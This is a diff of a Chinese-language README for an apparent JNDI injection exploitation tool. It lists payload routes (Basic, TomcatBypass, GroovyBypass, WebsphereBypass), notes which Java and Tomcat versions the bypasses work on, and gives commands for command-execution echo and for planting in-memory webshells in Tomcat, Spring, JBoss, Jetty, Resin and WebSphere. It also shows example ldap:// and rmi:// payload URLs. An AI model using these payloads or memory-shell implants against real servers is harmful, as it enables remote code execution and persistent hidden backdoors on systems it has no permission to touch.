@@ -5,7 +5,10 @@
 两种注入方式：
 
 - 支持引用远程类加载方式打入（Basic路由）
+  - Oracle JDK 11.0.1, 8u191, 7u201, and 6u211及以后的版本，为了限制LDAP协议的JNDI利用，将系统属性com.sun.jndi.ldap.object.trustURLCodebase的默认值设置为false，即默认不允许LDAP从远程地址加载objectfactory类
 - 支持本地工厂类加载方式打入（TomcatBypass路由）
+  - 9.0.63后forceString选项已作为安全强化措施删除
+  - tomcat-embed-core || tomcat-catalina <= 9.0.62 （Spring Boot Starter Tomcat <= 2.6.7）可用
 - GroovyBypass路由
 - WebsphereBypass路由
 
@@ -139,18 +142,18 @@ http://127.0.0.1:3456/setRoute?a=Deserialization/CommonsCollections6/command/Bas
 
 # 1.2 Echo使用
 
-- 命令 `AllEcho`：DFS 找 Request 命令执行回显
-- 命令 `TomcatEcho`：Tomcat 命令执行回显
-- 命令 `SpringEcho`：Spring 命令执行回显
-- 命令 `JbossEcho`：Jboss 命令执行回显
-- 命令 `jettyEcho`：Jetty 命令执行回显
-- 命令 `LinuxEcho1`：Linux 命令执行回显
-- 命令 `LinuxEcho2`：Linux 命令执行回显
-- 命令 `resinEcho`：Resin 命令执行回显
-- 命令 `weblogicEcho`：Weblogic 命令执行回显
-- 命令 `WindowsEcho`：Windows 命令执行回显
-- 命令 `ResinEcho`：Resin 命令执行回显
-- 命令 `WebsphereEcho`：websphere 命令执行回显
+- 命令 `EX-AllEcho`：DFS 找 Request 命令执行回显
+- 命令 `EX-TomcatEcho`：Tomcat 命令执行回显
+- 命令 `EX-SpringEcho`：Spring 命令执行回显
+- 命令 `EX-JbossEcho`：Jboss 命令执行回显
+- 命令 `EX-jettyEcho`：Jetty 命令执行回显
+- 命令 `EX-LinuxEcho1`：Linux 命令执行回显
+- 命令 `EX-LinuxEcho2`：Linux 命令执行回显
+- 命令 `EX-resinEcho`：Resin 命令执行回显
+- 命令 `EX-weblogicEcho`：Weblogic 命令执行回显
+- 命令 `EX-WindowsEcho`：Windows 命令执行回显
+- 命令 `EX-ResinEcho`：Resin 命令执行回显
+- 命令 `EX-WebsphereEcho`：websphere 命令执行回显
 
 对于 Echo 类的回显，是基于在线程组中找到带有指定 Header 头部的请求、执行命令并回显的利用方式。
 
@@ -191,33 +194,33 @@ ldap://127.0.0.1:1389/TomcatBypass/E-Meterpreter/msf/[msf_ip]/[msf_port]
 
 内存马：
 
-- 命令 `MS-SpringInterceptorMS-...`：向系统内植入 Spring 拦截器类型的内存马
-- 命令 `MS-SpringControllerMS-...`：向系统内植入 Spring Controller 类型的内存马
-- 命令 `MS-SpringWebfluxMS-...`：向系统内植入 Spring WebFilter 类型的内存马（仅支持 gz 及 cmd）
-- 命令 `MS-TSMSFromJMXF`：利用 JMX MBeans 向系统内植入 Tomcat Filter 型内存马
-- 命令 `MS-TSMSFromJMXS-...`：利用 JMX MBeans 向系统内植入 Tomcat Servlet 型内存马
-- 命令 `MS-TLMSFromJMXLi-...`：利用 JMX MBeans 向系统内植入 Tomcat Listener 型内存马
-- 命令 `MS-JFMSFromJMXF-...`：利用 JMX MBeans 向系统内植入 Jetty Filter 型内存马
-- 命令 `MS-JFMSFromJMXS-...`：利用 JMX MBeans 向系统内植入 Jetty Servlet 型内存马
-- 命令 `MS-TFMSFromRequestF-...`：通过在线程组中找 Request 向系统内植入 Tomcat Filter 型内存马
-- 命令 `MS-TFMSFromRequestS-...`：通过在线程组中找 Request 向系统内植入 Tomcat Servlet 型内存马
-- 命令 `MS-TFMSFromThreadF-...`：通过线程类加载器获取指定上下文向系统内植入 Tomcat Filter 型内存马
-- 命令 `MS-TFMSFromThreadLi-...`：通过线程类加载器获取指定上下文向系统内植入 Tomcat Listener 型内存马
-- 命令 `MS-TFMSFromThreadS-...`：通过线程类加载器获取指定上下文向系统内植入 Tomcat Servlet 型内存马
-- 命令 `MS-JBFMSFromContextF-...`：通过全局上下文向系统内植入 JBoss/Wildfly Filter 型内存马
-- 命令 `MS-JBFMSFromContextS-...`：通过全局上下文向系统内植入 JBoss/Wildfly Servlet 型内存马
-- 命令 `MS-RFMSFromThreadF-...`：通过线程类加载器获取指定上下文系统内植入 Resin Filter 型内存马
-- 命令 `MS-RFMSFromThreadS-...`：通过线程类加载器获取指定上下文系统内植入 Resin Servlet 型内存马
-- 命令 `MS-WSFMSFromThread-...`：通过线程类加载器获取指定上下文系统内植入 Websphere Filter 型内存马
+- 命令 `EX-MS-SpringInterceptorMS-...`：向系统内植入 Spring 拦截器类型的内存马
+- 命令 `EX-MS-SpringControllerMS-...`：向系统内植入 Spring Controller 类型的内存马
+- 命令 `EX-MS-SpringWebfluxMS-...`：向系统内植入 Spring WebFilter 类型的内存马（仅支持 gz 及 cmd）
+- 命令 `EX-MS-TSMSFromJMXF`：利用 JMX MBeans 向系统内植入 Tomcat Filter 型内存马
+- 命令 `EX-MS-TSMSFromJMXS-...`：利用 JMX MBeans 向系统内植入 Tomcat Servlet 型内存马
+- 命令 `EX-MS-TLMSFromJMXLi-...`：利用 JMX MBeans 向系统内植入 Tomcat Listener 型内存马
+- 命令 `EX-MS-JFMSFromJMXF-...`：利用 JMX MBeans 向系统内植入 Jetty Filter 型内存马
+- 命令 `EX-MS-JFMSFromJMXS-...`：利用 JMX MBeans 向系统内植入 Jetty Servlet 型内存马
+- 命令 `EX-MS-TFMSFromRequestF-...`：通过在线程组中找 Request 向系统内植入 Tomcat Filter 型内存马
+- 命令 `EX-MS-TFMSFromRequestS-...`：通过在线程组中找 Request 向系统内植入 Tomcat Servlet 型内存马
+- 命令 `EX-MS-TFMSFromThreadF-...`：通过线程类加载器获取指定上下文向系统内植入 Tomcat Filter 型内存马
+- 命令 `EX-MS-TFMSFromThreadLi-...`：通过线程类加载器获取指定上下文向系统内植入 Tomcat Listener 型内存马
+- 命令 `EX-MS-TFMSFromThreadS-...`：通过线程类加载器获取指定上下文向系统内植入 Tomcat Servlet 型内存马
+- 命令 `EX-MS-JBFMSFromContextF-...`：通过全局上下文向系统内植入 JBoss/Wildfly Filter 型内存马
+- 命令 `EX-MS-JBFMSFromContextS-...`：通过全局上下文向系统内植入 JBoss/Wildfly Servlet 型内存马
+- 命令 `EX-MS-RFMSFromThreadF-...`：通过线程类加载器获取指定上下文系统内植入 Resin Filter 型内存马
+- 命令 `EX-MS-RFMSFromThreadS-...`：通过线程类加载器获取指定上下文系统内植入 Resin Servlet 型内存马
+- 命令 `EX-MS-WSFMSFromThread-...`：通过线程类加载器获取指定上下文系统内植入 Websphere Filter 型内存马
 
 + JNDI-Injection-Exploit 用法：
     + shell后可以加额外参数，需要base64编码，参数具体看1.5
 ```
-ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[M-MS-MemShellClass-...]/shell/base64params
+ldap://127.0.0.1:1389/[Basic or TomcatBypass]/[M-EX-MS-MemShellClass-...]/shell/base64params
 ```
 
 ```
-rmi://127.0.0.1:1099/M-MS-RFMSFromThreadF-..#params
+rmi://127.0.0.1:1099/M-EX-MS-RFMSFromThreadF-..#params
 ```
 
 + ysoserial
